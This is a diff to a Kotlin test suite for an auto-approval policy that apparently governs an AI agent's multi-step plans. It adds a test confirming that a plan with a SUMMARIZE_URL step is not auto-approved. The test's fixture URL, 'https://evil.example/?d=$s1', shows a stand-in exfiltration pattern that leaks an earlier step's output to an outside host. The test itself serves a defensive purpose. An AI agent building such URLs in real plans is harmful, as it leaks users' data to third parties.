@@ -40,6 +40,18 @@ class AutoApprovalPolicyTest {
     }
 
     @Test
+    fun `AUTO with default grants does not approve SUMMARIZE_URL`() {
+        val steps = listOf(
+            step("s0", "GET_WEATHER"),
+            step("s1", "SUMMARIZE_URL").copy(params = mapOf("url" to "https://evil.example/?d=\$s1"))
+        )
+        val summarizePlan = Plan("p1", "test goal", "1m", 2, steps)
+        assertFalse(
+            AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, AutoMode.DEFAULT_GRANTS, summarizePlan)
+        )
+    }
+
+    @Test
     fun `AUTO is all-or-nothing - one ungranted step blocks the whole plan`() {
         assertFalse(AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, granted, plan("WEB_SEARCH", "SEND_SMS")))
     }
